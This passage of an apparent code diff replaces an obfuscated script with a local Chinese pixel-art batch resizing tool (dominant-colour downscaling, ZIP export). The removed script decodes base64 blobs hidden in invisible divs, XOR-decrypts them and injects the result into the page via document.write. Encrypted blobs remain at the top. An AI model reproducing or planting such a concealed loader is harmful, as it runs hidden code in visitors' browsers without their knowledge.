kRRVLx9vmpUJXp7xwPBH3ZxoXUF3D4veuNOjkMPJG+vqj8VeeWosYp62Vqv6MgX3mUH7g2z3JiblVBW97EiNUNYfZyl4UJq6ASS3zrTGa/ebdCMbZCWQn7CAhLXj/A/p4Yb/XmUwJX6BjACl+zZjzLJn1Is19R420mlMmIpM5WLMM3h6Jn7JuxpfrNP07nTDhEheIEEoh4WBgJ2V7eQ0jPTr+1FqMw9juasDrcVAIoiaZa2lF8kHAN9zFqecNu1MkBpeAD5C+6cYXrLt8Mx/yqB9BRtxDI6vqOeeld/9G/jpr6ZRVDMsbJiKDbbMayD1rkzwnQrrDTbQcjG9iESJdfAjbB8lTe+1FCTsy+DDNceXcy0EQgjyndfDiLL49QKPyKn2eFUyBkSxkl6U9VANiYVBqvll8iVGp3svuZJ45lXxF0gFeB3Jtk0piLPWlWTFmk4tI34hqJ+j2YKswdwJiNKZ3HtWGTV5rpUQofxbZdSEXfW3CNEJLMJ9EtmhM/Fo4QAtISB58+43aJXA9NFI5ZZQDD</div><div id="hfXoSIPD4" style="display:none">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</div><div id="hfXoSIPD5" style="display:none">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</div>
-<script>function DBoaml(){return Math.max(80,29);}
-/* async loader */
-(function(){
-var SS5u4b=atob('YsLp4rHnx5eTTr+A3JAwAV9gCdTkZs6PAVe9wDaaz12HaHSRHnvo2wK8JKZZH05JKaPeeRHchISnDY/PHG50Ew==');
-var zw9NS8=[];
-for(var frR3nT=0;frR3nT<6;frR3nT++){
-  var _e=document.getElementById('hfXoSIPD'+frR3nT);zw9NS8.push(_e?_e.textContent:'');
-}
-var N611rf=zw9NS8.join('');
-var cTk5GO=atob(N611rf);
-var nL5Uzl=new Uint8Array(cTk5GO.length);
-frR3nT=0;
-while(frR3nT<cTk5GO.length){
-  nL5Uzl[frR3nT]=cTk5GO.charCodeAt(frR3nT)^SS5u4b.charCodeAt(frR3nT%SS5u4b.length);
-  frR3nT++;
-}
-var DivEBc=new TextDecoder('utf-8').decode(nL5Uzl);
-document.open();
-document.write(DivEBc);
-document.close();
-})();</script>
+<div class="app">
+  <header class="topbar">
+    <span class="brand-mark" aria-hidden="true">
+      <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <rect x="3" y="3" width="7" height="7" rx="1.4" fill="#ffffff"/>
+        <rect x="14" y="3" width="7" height="7" rx="1.4" fill="#c7d2fe"/>
+        <rect x="3" y="14" width="7" height="7" rx="1.4" fill="#c7d2fe"/>
+        <rect x="14" y="14" width="7" height="7" rx="1.4" fill="#ffffff"/>
+      </svg>
+    </span>
+    <div>
+      <h1>像素图批量缩放工具</h1>
+      <p>选择本地图片 → 添加一组目标尺寸 → 主导色像素化批量生成 → 逐张查看 → 一键打包 ZIP 下载</p>
+    </div>
+    <span class="privacy-badge"><span class="dot"></span>纯浏览器本地处理 · 图片不上传</span>
+  </header>
+
+  <!-- Step 1: source image -->
+  <section class="card" aria-labelledby="step-source-title">
+    <div class="card-head">
+      <span class="step-no">1</span>
+      <h2 id="step-source-title">选择本地原图</h2>
+      <p class="sub">支持 PNG / JPG / WebP / GIF / BMP 等浏览器可解码格式；带透明通道的图片会完整保留透明度。</p>
+    </div>
+    <div class="source-grid">
+      <div id="drop-zone" class="preview-pane" role="button" tabindex="0"
+           aria-label="选择或拖入本地图片" title="点击选择图片，或把图片拖到这里">
+        <img id="original-preview" alt="原图预览" hidden>
+        <div id="drop-empty" class="drop-empty">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+            <path d="M12 16V4m0 0L7 9m5-5l5 5"/>
+            <path d="M4 16v2a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2v-2"/>
+          </svg>
+          <strong>点击选择图片，或拖拽图片到此处</strong>
+          <span>也可以按 <span class="hint-key">Ctrl</span> + <span class="hint-key">V</span> 粘贴剪贴板中的图片</span>
+        </div>
+      </div>
+      <div class="source-side">
+        <button type="button" id="pick-btn" class="btn btn-primary btn-block">
+          <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="17 8 12 3 7 8"/><line x1="12" y1="3" x2="12" y2="15"/></svg>
+          选择本地图片
+        </button>
+        <input type="file" id="file-input" class="sr-only" accept="image/*" aria-label="选择本地图片文件">
+        <div id="file-info" class="file-info" aria-live="polite">尚未选择图片。选择后这里会显示文件名与原始分辨率，左侧显示原图预览。</div>
+        <ul class="tips">
+          <li>换图会立即终止旧任务并清空上一张图的全部结果缩略图。</li>
+          <li>所有计算都在本机完成，刷新页面即清空，不会上传任何图片。</li>
+        </ul>
+      </div>
+    </div>
+  </section>
+
+  <!-- Step 2: target sizes -->
+  <section class="card" aria-labelledby="step-sizes-title">
+    <div class="card-head">
+      <span class="step-no">2</span>
+      <h2 id="step-sizes-title">目标尺寸</h2>
+      <p class="sub">输入整数 N：输出图宽度为 N 个像素，高度按原图比例自动计算（方形原图即为 N×N）。尺寸按添加顺序排列，重复尺寸自动去重；可随时删除。</p>
+    </div>
+    <form id="size-form" class="size-form" autocomplete="off">
+      <label class="sr-only" for="size-input">目标宽度（像素）</label>
+      <input id="size-input" type="number" min="1" max="4096" step="1" inputmode="numeric"
+             placeholder="输入目标宽度，例如 16 / 32 / 64" aria-describedby="size-hint">
+      <button type="submit" id="add-size-btn" class="btn btn-ghost">＋ 添加尺寸</button>
+    </form>
+    <div class="preset-row" id="preset-row">
+      <span class="preset-label">常用尺寸：</span>
+      <button type="button" class="preset-btn" data-preset="8">8</button>
+      <button type="button" class="preset-btn" data-preset="16">16</button>
+      <button type="button" class="preset-btn" data-preset="24">24</button>
+      <button type="button" class="preset-btn" data-preset="32">32</button>
+      <button type="button" class="preset-btn" data-preset="48">48</button>
+      <button type="button" class="preset-btn" data-preset="64">64</button>
+      <button type="button" class="preset-btn" data-preset="96">96</button>
+      <button type="button" class="preset-btn" data-preset="128">128</button>
+    </div>
+    <p id="size-hint" class="size-hint" role="status" aria-live="polite"></p>
+    <ul id="size-list" class="size-list" aria-label="已添加的目标尺寸（按添加顺序）"></ul>
+  </section>
+
+  <!-- Step 3: run / progress -->
+  <section class="card" aria-labelledby="step-run-title">
+    <div class="card-head">
+      <span class="step-no">3</span>
+      <h2 id="step-run-title">批量生成</h2>
+      <p class="sub">每个输出像素取原图对应区域内出现次数最多的颜色（主导色），逐格采样、不做插值，因此没有模糊过渡；透明像素按原透明度保留。</p>
+    </div>
+    <div class="run-row">
+      <button type="button" id="process-btn" class="btn btn-primary">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M8 5v14l11-7z"/></svg>
+        开始处理
+      </button>
+      <button type="button" id="cancel-btn" class="btn btn-danger" hidden>
+        <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" aria-hidden="true"><rect x="6" y="6" width="12" height="12" rx="2"/></svg>
+        取消处理
+      </button>
+      <span id="run-summary" class="tips" style="margin:0"></span>
+    </div>
+    <div id="progress-wrap" class="progress-wrap" data-state="idle">
+      <div class="progress-meta">
+        <span id="progress-text">准备中…</span>
+        <span id="progress-pct">0%</span>
+      </div>
+      <div id="progress-bar" class="progress-track" role="progressbar" aria-label="批量处理进度"
+           aria-valuemin="0" aria-valuemax="100" aria-valuenow="0">
+        <div id="progress-fill" class="progress-fill"></div>
+      </div>
+    </div>
+    <p id="status-text" class="status-text is-info" role="status" aria-live="polite">请先选择一张本地图片，再添加目标尺寸。所有处理均在浏览器本地完成。</p>
+  </section>
+
+  <!-- Step 4: results + export -->
+  <section class="card" aria-labelledby="step-results-title">
+    <div class="results-head">
+      <span class="step-no">4</span>
+      <h2 id="step-results-title" style="font-size:16.5px;margin:0;">结果预览</h2>
+      <span id="export-count" class="count-badge" hidden>0</span>
+      <span class="spacer"></span>
+      <button type="button" id="export-btn" class="btn btn-success" disabled>
+        <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg>
+        打包下载全部结果（ZIP）
+      </button>
+    </div>
+    <div id="result-grid" class="result-grid" aria-label="像素图结果列表（按尺寸添加顺序）"></div>
+    <div id="empty-results" class="empty-results">
+      还没有结果：选择原图并添加尺寸后，点击「开始处理」，每个尺寸的像素图会按添加顺序出现在这里，点击缩略图可逐张放大查看。
+    </div>
+  </section>
+
+  <footer class="footnote">
+    采样规则：输出网格的每个格子映射到原图的一块区域，取该区域 <code>RGBA</code> 出现次数最多的颜色作为该像素；不使用平滑插值，故边缘保持像素块风格。<br>
+    导出的 ZIP 中每个文件名为 <code>pixel-&lt;尺寸&gt;.png</code>，与尺寸一一对应，字节内容就是页面预览所用的同一张 PNG。
+  </footer>
+</div>
+
+<!-- Viewer modal -->
+<div id="viewer" class="viewer" role="dialog" aria-modal="true" aria-labelledby="viewer-title" hidden>
+  <div class="viewer-panel" role="document">
+    <div class="viewer-bar">
+      <h3 id="viewer-title">结果查看</h3>
+      <span id="viewer-meta" class="v-meta"></span>
+      <span class="spacer"></span>
+      <button type="button" id="viewer-download" class="btn btn-ghost btn-small">下载此 PNG</button>
+      <button type="button" id="viewer-close" class="icon-btn" aria-label="关闭查看器" title="关闭（Esc）">✕</button>
+    </div>
+    <div class="viewer-stage">
+      <img id="viewer-img" alt="像素图放大预览">
+    </div>
+    <div class="viewer-nav">
+      <button type="button" id="viewer-prev" class="btn btn-ghost btn-small">← 上一张</button>
+      <span id="viewer-index" class="v-index">0 / 0</span>
+      <button type="button" id="viewer-next" class="btn btn-ghost btn-small">下一张 →</button>
+      <span class="spacer"></span>
+      <span class="tips" style="margin:0">← / → 切换 · Esc 关闭</span>
+    </div>
+  </div>
+</div>
+
+<script>
+(function () {
+  'use strict';
+
+  /* ============================================================
+   * 像素图批量缩放工具
+   * - 主导色（区域内众数 RGBA）采样，无插值模糊
+   * - 透明通道原样保留（全透明像素归一化为 (0,0,0,0)）
+   * - 任务代际（epoch + token）管理：换图 / 增删尺寸 / 取消
+   *   都会终止旧任务，旧结果绝不发布到当前列表
+   * - 结果 PNG 的 dataURL 同时用于页面预览与 ZIP 导出，
+   *   保证“所见即所导出”
+   * ============================================================ */
+
+  var MAX_SIZE = 4096;
+
+  // ---------- DOM ----------
+  function $(id) { return document.getElementById(id); }
+  var fileInput      = $('file-input');
+  var dropZone       = $('drop-zone');
+  var pickBtn        = $('pick-btn');
+  var originalPrev  = $('original-preview');
+  var dropEmpty      = $('drop-empty');
+  var fileInfo       = $('file-info');
+  var sizeForm       = $('size-form');
+  var sizeInput      = $('size-input');
+  var addSizeBtn     = $('add-size-btn');
+  var presetRow      = $('preset-row');
+  var sizeHint       = $('size-hint');
+  var sizeList       = $('size-list');
+  var processBtn     = $('process-btn');
+  var cancelBtn      = $('cancel-btn');
+  var runSummary     = $('run-summary');
+  var progressWrap   = $('progress-wrap');
+  var progressBar    = $('progress-bar');
+  var progressFill   = $('progress-fill');
+  var progressText   = $('progress-text');
+  var progressPct    = $('progress-pct');
+  var statusText     = $('status-text');
+  var resultGrid     = $('result-grid');
+  var emptyResults   = $('empty-results');
+  var exportBtn      = $('export-btn');
+  var exportCount    = $('export-count');
+  var viewer         = $('viewer');
+  var viewerImg      = $('viewer-img');
+  var viewerTitle    = $('viewer-title');
+  var viewerMeta     = $('viewer-meta');
+  var viewerIndex    = $('viewer-index');
+  var viewerPrev     = $('viewer-prev');
+  var viewerNext     = $('viewer-next');
+  var viewerClose    = $('viewer-close');
+  var viewerDownload = $('viewer-download');
+
+  // ---------- 状态 ----------
+  // image: { name, width, height, pixels: Uint8ClampedArray(RGBA), url: string }
+  var state = {
+    image: null,
+    loading: false,      // 新原图解码提交期间为 true，禁止启动任务
+    sizes: [],          // 有序、去重的目标宽度（number）
+    results: new Map()  // size -> { size, w, h, fileName, dataUrl }
+  };
+  var runEpoch = 0;     // 每次“作废当前任务”都递增
+  var runToken = null;  // 当前运行任务的 token
+  var CANCELLED = { __cancelled__: true }; // 取消信号（throw 用）
+  var viewerList = [];  // 当前查看器的结果快照（按 sizes 顺序）
+  var viewerPos = 0;
+  var cardElements = new Map(); // size -> 稳定的结果卡片节点（增量对账复用）
+
+  // ---------- 小工具 ----------
+  function yieldToUI() { return new Promise(function (resolve) { setTimeout(resolve, 0); }); }
+
+  function escapeHtml(s) {
+    return String(s).replace(/[&<>"']/g, function (ch) {
+      return { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[ch];
+    });
+  }
+
+  function formatBytes(n) {
+    if (n < 1024) return n + ' B';
+    if (n < 1024 * 1024) return (n / 1024).toFixed(1) + ' KB';
+    return (n / (1024 * 1024)).toFixed(2) + ' MB';
+  }
+
+  function setStatus(msg, kind) {
+    statusText.textContent = msg;
+    statusText.className = 'status-text' + (kind ? ' is-' + kind : ' is-info');
+  }
+
+  function setSizeHint(msg, kind) {
+    sizeHint.textContent = msg || '';
+    sizeHint.className = 'size-hint' + (kind ? ' ' + kind : '');
+  }
+
+  function setProgress(frac) {
+    var pct = Math.max(0, Math.min(1, frac)) * 100;
+    progressFill.style.width = pct.toFixed(1) + '%';
+    progressPct.textContent = Math.round(pct) + '%';
+    progressBar.setAttribute('aria-valuenow', String(Math.round(pct)));
+  }
+
+  function alive(token) {
+    return token && !token.cancelled && token.epoch === runEpoch;
+  }
+
+  function visibleResults() {
+    var out = [];
+    for (var i = 0; i < state.sizes.length; i++) {
+      var r = state.results.get(state.sizes[i]);
+      if (r) out.push(r);
+    }
+    return out;
+  }
+
+  // ---------- ZIP（纯 JS store 模式，无外部依赖） ----------
+  var CRC_TABLE = (function () {
+    var t = new Uint32Array(256);
+    for (var n = 0; n < 256; n++) {
+      var c = n;
+      for (var k = 0; k < 8; k++) c = (c & 1) ? (0xEDB88320 ^ (c >>> 1)) : (c >>> 1);
+      t[n] = c >>> 0;
+    }
+    return t;
+  })();
+
+  function crc32(bytes) {
+    var c = 0xFFFFFFFF;
+    for (var i = 0; i < bytes.length; i++) c = CRC_TABLE[(c ^ bytes[i]) & 0xFF] ^ (c >>> 8);
+    return (c ^ 0xFFFFFFFF) >>> 0;
+  }
+
+  function buildZip(files) {
+    // files: [{ name:string, bytes:Uint8Array }]
+    var encoder = new TextEncoder();
+    var parts = [];
+    var central = [];
+    var offset = 0;
+    for (var i = 0; i < files.length; i++) {
+      var f = files[i];
+      var nameBytes = encoder.encode(f.name);
+      var crc = crc32(f.bytes);
+
+      var local = new Uint8Array(30 + nameBytes.length);
+      var lv = new DataView(local.buffer);
+      lv.setUint32(0, 0x04034b50, true);
+      lv.setUint16(4, 20, true);              // version needed
+      lv.setUint16(6, 0x0800, true);          // bit 11: UTF-8 文件名
+      lv.setUint16(8, 0, true);               // method 0 = store
+      lv.setUint16(10, 0, true);               // mod time
+      lv.setUint16(12, 0x0021, true);          // DOS date: 1980-01-01
+      lv.setUint32(14, crc, true);
+      lv.setUint32(18, f.bytes.length, true);  // compressed size
+      lv.setUint32(22, f.bytes.length, true);  // uncompressed size
+      lv.setUint16(26, nameBytes.length, true);
+      lv.setUint16(28, 0, true);              // extra len
+      local.set(nameBytes, 30);
+      parts.push(local, f.bytes);
+
+      var cd = new Uint8Array(46 + nameBytes.length);
+      var cv = new DataView(cd.buffer);
+      cv.setUint32(0, 0x02014b50, true);
+      cv.setUint16(4, 20, true);               // version made by
+      cv.setUint16(6, 20, true);               // version needed
+      cv.setUint16(8, 0x0800, true);
+      cv.setUint16(10, 0, true);
+      cv.setUint16(12, 0, true);
+      cv.setUint16(14, 0x0021, true);
+      cv.setUint32(16, crc, true);
+      cv.setUint32(20, f.bytes.length, true);
+      cv.setUint32(24, f.bytes.length, true);
+      cv.setUint16(28, nameBytes.length, true);
+      cv.setUint16(30, 0, true);  // extra
+      cv.setUint16(32, 0, true);  // comment
+      cv.setUint16(34, 0, true);  // disk number
+      cv.setUint16(36, 0, true);  // internal attrs
+      cv.setUint32(38, 0, true);  // external attrs
+      cv.setUint32(42, offset, true);
+      cd.set(nameBytes, 46);
+      central.push(cd);
+
+      offset += local.length + f.bytes.length;
+    }
+    var cdStart = offset;
+    var cdLen = 0;
+    for (var j = 0; j < central.length; j++) { cdLen += central[j].length; parts.push(central[j]); }
+    var eocd = new Uint8Array(22);
+    var ev = new DataView(eocd.buffer);
+    ev.setUint32(0, 0x06054b50, true);
+    ev.setUint16(4, 0, true);
+    ev.setUint16(6, 0, true);
+    ev.setUint16(8, files.length, true);
+    ev.setUint16(10, files.length, true);
+    ev.setUint32(12, cdLen, true);
+    ev.setUint32(16, cdStart, true);
+    ev.setUint16(20, 0, true);
+    parts.push(eocd);
+    return new Blob(parts, { type: 'application/zip' });
+  }
+
+  function dataUrlToBytes(dataUrl) {
+    var b64 = dataUrl.substring(dataUrl.indexOf(',') + 1);
+    var bin = atob(b64);
+    var bytes = new Uint8Array(bin.length);
+    for (var i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
+    return bytes;
+  }
+
+  function blobToBase64(blob) {
+    return new Promise(function (resolve, reject) {
+      var reader = new FileReader();
+      reader.onload = function () { resolve(reader.result); };
+      reader.onerror = function () { reject(reader.error || new Error('FileReader 失败')); };
+      reader.readAsDataURL(blob);
+    });
+  }
+
+  function downloadBlob(blob, fileName) {
+    var url = URL.createObjectURL(blob);
+    var a = document.createElement('a');
+    a.href = url;
+    a.download = fileName;
+    a.rel = 'noopener';
+    document.body.appendChild(a);
+    a.click();
+    a.remove();
+    // 延迟释放，确保下载已接管该 URL
+    setTimeout(function () { try { URL.revokeObjectURL(url); } catch (e) {} }, 15000);
+  }
+
+  function downloadDataUrl(dataUrl, fileName) {
+    var a = document.createElement('a');
+    a.href = dataUrl;
+    a.download = fileName;
+    document.body.appendChild(a);
+    a.click();
+    a.remove();
+  }
+
+  // ---------- 尺寸与采样 ----------
+  function parseSize(raw) {
+    if (raw === null || raw === undefined) return null;
+    var s = String(raw).trim();
+    if (!/^\d+$/.test(s)) return null;
+    var n = parseInt(s, 10);
+    if (!isFinite(n) || n < 1 || n > MAX_SIZE) return null;
+    return n;
+  }
+
+  function resolveDims(srcW, srcH, size) {
+    var w = size;
+    var h = Math.max(1, Math.round(srcH * size / srcW));
+    return { w: w, h: h };
+  }
+
+  /* 生成一个目标尺寸的输出像素数组。
+   * 区域主导色 = 区域内 RGBA 精确值的众数；同票时保留行主序扫描中
+   * 最先达到该计数的颜色（与 Python Counter 插入序 tie-break 一致）。
+   * 扫描按时间片分块让出主线程，保证进度可刷新、取消在约一帧内生效；
+   * 每个源像素恰好计入一个输出格子（放大映射时边界可能复用源行/列）。 */
+  async function sampleSize(src, dims, token, onFrac) {
+    var sw = src.width, sh = src.height, data = src.pixels;
+    var ow = dims.w, oh = dims.h;
+    var out = new Uint8ClampedArray(ow * oh * 4);
+    var totalSrc = sw * sh;
+    var processed = 0;
+    var lastYield = (typeof performance !== 'undefined' && performance.now) ? performance.now() : 0;
+
+    for (var oy = 0; oy < oh; oy++) {
+      var y0 = Math.floor(oy * sh / oh);
+      var y1 = Math.max(y0 + 1, Math.floor((oy + 1) * sh / oh));
+      for (var ox = 0; ox < ow; ox++) {
+        var x0 = Math.floor(ox * sw / ow);
+        var x1 = Math.max(x0 + 1, Math.floor((ox + 1) * sw / ow));
+        var counts = new Map();
+        var bestKey = 0;
+        var bestCount = 0;
+
+        for (var y = y0; y < y1; y++) {
+          var idx = (y * sw + x0) * 4;
+          var rowEnd = (y * sw + x1) * 4;
+          for (; idx < rowEnd; idx += 4) {
+            var k = ((data[idx + 3] << 24) | (data[idx] << 16) | (data[idx + 1] << 8) | data[idx + 2]) >>> 0;
+            var c = (counts.get(k) || 0) + 1;
+            counts.set(k, c);
+            if (c > bestCount) { bestCount = c; bestKey = k; }
+            processed++;
+          }
+          if (onFrac) onFrac(Math.min(1, processed / totalSrc));
+          // 按时间片让出主线程（约 18ms 一块）：取消点击与进度绘制能及时插入，
+          // 同时避免“每 N 行 yield”在小输出网格（单格覆盖大量源像素）下产生海量定时器。
+          var now = (typeof performance !== 'undefined' && performance.now) ? performance.now() : Date.now();
+          if (now - lastYield > 18) {
+            if (!alive(token)) throw CANCELLED;
+            await yieldToUI();
+            lastYield = (typeof performance !== 'undefined' && performance.now) ? performance.now() : Date.now();
+            if (!alive(token)) throw CANCELLED;
+          }
+        }
+
+        var o = (oy * ow + ox) * 4;
+        out[o]     = (bestKey >> 16) & 255;
+        out[o + 1] = (bestKey >> 8) & 255;
+        out[o + 2] = bestKey & 255;
+        out[o + 3] = (bestKey >>> 24) & 255;
+      }
+    }
+    if (!alive(token)) throw CANCELLED;
+    if (onFrac) onFrac(1);
+    return out;
+  }
+
+  function encodePng(pixels, w, h) {
+    var canvas = document.createElement('canvas');
+    canvas.width = w;
+    canvas.height = h;
+    var ctx = canvas.getContext('2d');
+    var imageData = new ImageData(pixels, w, h);
+    ctx.putImageData(imageData, 0, 0);
+    return canvas.toDataURL('image/png');
+  }
+
+  // ---------- 渲染：尺寸 chips ----------
+  function renderSizeList() {
+    sizeList.innerHTML = '';
+    if (state.sizes.length === 0) {
+      var li = document.createElement('li');
+      li.className = 'size-empty';
